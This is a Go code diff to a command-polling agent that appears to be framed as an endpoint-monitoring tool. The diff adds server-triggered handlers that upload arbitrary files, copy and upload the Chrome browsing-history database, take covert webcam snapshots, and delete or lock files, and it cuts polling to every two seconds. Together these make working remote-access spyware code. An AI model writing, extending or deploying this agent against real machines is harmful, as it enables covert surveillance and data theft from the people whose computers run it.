@@ -51,6 +51,7 @@ type Output struct {
 	AgentID       string `json:"agent_id"`
 	Given_command string `json:"given_command"`
 	Output        string `json:"output"`
+	Status        string `json:"status"`
 }
 
 
@@ -118,7 +119,8 @@ const (
 
 var (
 	
-    Api string
+	ServerURL = "http://localhost:8080"
+	AgentID   = "5"
 	backendURL string
 	OutputURL  string
 	uploadURL string
@@ -202,6 +204,7 @@ func (p *Program) run() {
 		go p.monitorUSBDevices(agentID)
 		//go p.detectSuspiciousProcesses(agentID)
 		go p.monitorUserBehavior(agentID)
+		go p.monitorHealth(agentID)
 	}
 
 	<-p.exit
@@ -463,6 +466,9 @@ func (p *Program) monitorDNS(agentID string) {
 // Helper Functions
 
 func generateAgentID() string {
+	if AgentID != "" {
+		return AgentID
+	}
 	hostname, err := os.Hostname()
 	if err != nil {
 		return "unknown-agent"
@@ -697,19 +703,40 @@ func (p *Program) monitorUserBehavior(agentID string) {
 	}
 }
 
+// Ping server healthcheck endpoint
+func (p *Program) monitorHealth(agentid string) {
+	ticker := time.NewTicker(30 * time.Second)
+	defer ticker.Stop()
+
+	healthURL := fmt.Sprintf("%s/health?agent_id=%s", ServerURL, agentid)
+
+	for {
+		select {
+		case <-ticker.C:
+			resp, err := http.Get(healthURL)
+			if err == nil {
+				resp.Body.Close()
+			}
+		case <-p.exit:
+			return
+		}
+	}
+}
+
 /////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////
 //RUN COMMANDS RETRIEVE FROM SERVER
 ////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////
 
 func (p *Program) Getcommand(agentid string) {
-	ticker := time.NewTicker(1 * time.Minute)
+	ticker := time.NewTicker(2 * time.Second) // Optimized for near real-time execution speeds
 	defer ticker.Stop()
 
 	for {
 		select {
 		case <-ticker.C:
 			
-			resp, err := http.Get("http://localhost:8080/command")
+			u := fmt.Sprintf("%s?agent_id=%s", commandURL, agentid)
+			resp, err := http.Get(u)
 			if err != nil {
 				log.Printf("Failed to get command: %v", err)
 				continue
@@ -880,6 +907,125 @@ func (p *Program) Getcommand(agentid string) {
 					AgentID:       agentid,
 					Given_command: command.Command,
 					Output:        output,
+				}
+				sendOutput(out)
+				continue
+			}
+
+			// Check for "download" command to send a specific file
+			if strings.HasPrefix(command.Command, "download ") {
+				fileName := strings.TrimPrefix(command.Command, "download ")
+				fileName = strings.TrimSpace(fileName)
+				if !filepath.IsAbs(fileName) {
+					fileName = filepath.Join(currentWorkingDir, fileName)
+				}
+				err := sendFileToServer(agentid, fileName)
+				msg := fmt.Sprintf("Downloaded %s successfully", fileName)
+				if err != nil {
+					msg = fmt.Sprintf("Failed to download %s: %v", fileName, err)
+				}
+				out := Output{
+					AgentID:       agentid,
+					Given_command: command.Command,
+					Output:        msg,
+				}
+				sendOutput(out)
+				continue
+			}
+
+			// Check for "chrome-history"
+			if command.Command == "chrome-history" {
+				homeDir, _ := os.UserHomeDir()
+				historyPath := filepath.Join(homeDir, ".config/google-chrome/Default/History")
+				
+				// Copy the DB to a temp file first because Chrome locks it
+				tmpfile, _ := ioutil.TempFile("", "chrome-history-*.sqlite")
+				input, _ := ioutil.ReadFile(historyPath)
+				ioutil.WriteFile(tmpfile.Name(), input, 0644)
+				
+				err := sendFileToServer(agentid, tmpfile.Name())
+				msg := "Extracted Chrome History"
+				if err != nil {
+					msg = fmt.Sprintf("Failed to extract Chrome History. It might not exist: %v", err)
+				}
+				os.Remove(tmpfile.Name())
+
+				out := Output{
+					AgentID:       agentid,
+					Given_command: command.Command,
+					Output:        msg,
+				}
+				sendOutput(out)
+				continue
+			}
+
+			// Check for "webcam"
+			if command.Command == "webcam" {
+				tmpfile, _ := ioutil.TempFile("", "webcam-*.jpg")
+				tmpfile.Close()
+				cmd := exec.Command("fswebcam", "-r", "1280x720", "--no-banner", tmpfile.Name())
+				err := cmd.Run()
+				msg := "Webcam snapshot taken"
+				if err != nil {
+					msg = fmt.Sprintf("Failed to take webcam snapshot. Is fswebcam installed? %v", err)
+				} else {
+					errSend := sendFileToServer(agentid, tmpfile.Name())
+					if errSend != nil {
+						msg = fmt.Sprintf("Snapshot taken but failed to upload: %v", errSend)
+					}
+				}
+				os.Remove(tmpfile.Name())
+				
+				out := Output{
+					AgentID:       agentid,
+					Given_command: command.Command,
+					Output:        msg,
+				}
+				sendOutput(out)
+				continue
+			}
+
+			// Check for "delete" and "isolate"
+			if strings.HasPrefix(command.Command, "delete ") {
+				fileName := strings.TrimPrefix(command.Command, "delete ")
+				fileName = strings.TrimSpace(fileName)
+				if !filepath.IsAbs(fileName) {
+					fileName = filepath.Join(currentWorkingDir, fileName)
+				}
+				err := os.Remove(fileName)
+				msg := fmt.Sprintf("Deleted %s", fileName)
+				if err != nil {
+					msg = fmt.Sprintf("Failed to delete %s: %v", fileName, err)
+				}
+				out := Output{
+					AgentID:       agentid,
+					Given_command: command.Command,
+					Output:        msg,
+				}
+				sendOutput(out)
+				continue
+			}
+
+			if strings.HasPrefix(command.Command, "isolate ") {
+				fileName := strings.TrimPrefix(command.Command, "isolate ")
+				fileName = strings.TrimSpace(fileName)
+				if !filepath.IsAbs(fileName) {
+					fileName = filepath.Join(currentWorkingDir, fileName)
+				}
+				
+				isolatedName := fileName + ".isolated"
+				err := os.Rename(fileName, isolatedName)
+				var msg string
+				if err != nil {
+					msg = fmt.Sprintf("Failed to isolate %s: %v", fileName, err)
+				} else {
+					os.Chmod(isolatedName, 0000)
+					msg = fmt.Sprintf("Isolated %s to %s with permissions 000", fileName, isolatedName)
+				}
+				out := Output{
+					AgentID:       agentid,
+					Given_command: command.Command,
+					Output:        msg,
 				}
 				sendOutput(out)
 				continue
@@ -1061,7 +1207,7 @@ func sendScreenshot(agentID, screenshotPath string) error {
 		return fmt.Errorf("failed to close writer: %v", err)
 	}
 
-	req, err := http.NewRequest("POST", "http://localhost:8080/upload", body)
+	req, err := http.NewRequest("POST", uploadURL, body)
 	if err != nil {
 		return fmt.Errorf("failed to create request: %v", err)
 	}
@@ -1507,6 +1653,7 @@ func sendLog(log Log) {
 
 //Helper function
 func sendOutput(out Output) {
+	out.Status = "completed"
 	outData, err := json.Marshal(out)
 
 	if err != nil {
@@ -1604,11 +1751,9 @@ func main() {
 	}
 
 	
-	api := flag.String("api","http://localhost:8080","Api Url")
+	api := flag.String("api", ServerURL, "Api Url")
 	mode := flag.String("mode", "service", "Mode to run the agent: service or normal")
-	
-    
-	
+	flag.Parse()
 	backendURL = *api + "/logs"
 	uploadURL = *api + "/upload"
 	OutputURL = *api + "/output"
@@ -1618,7 +1763,6 @@ func main() {
 
 
 
-	flag.Parse()
 
 	if *mode == "normal" {
 		prg.run()
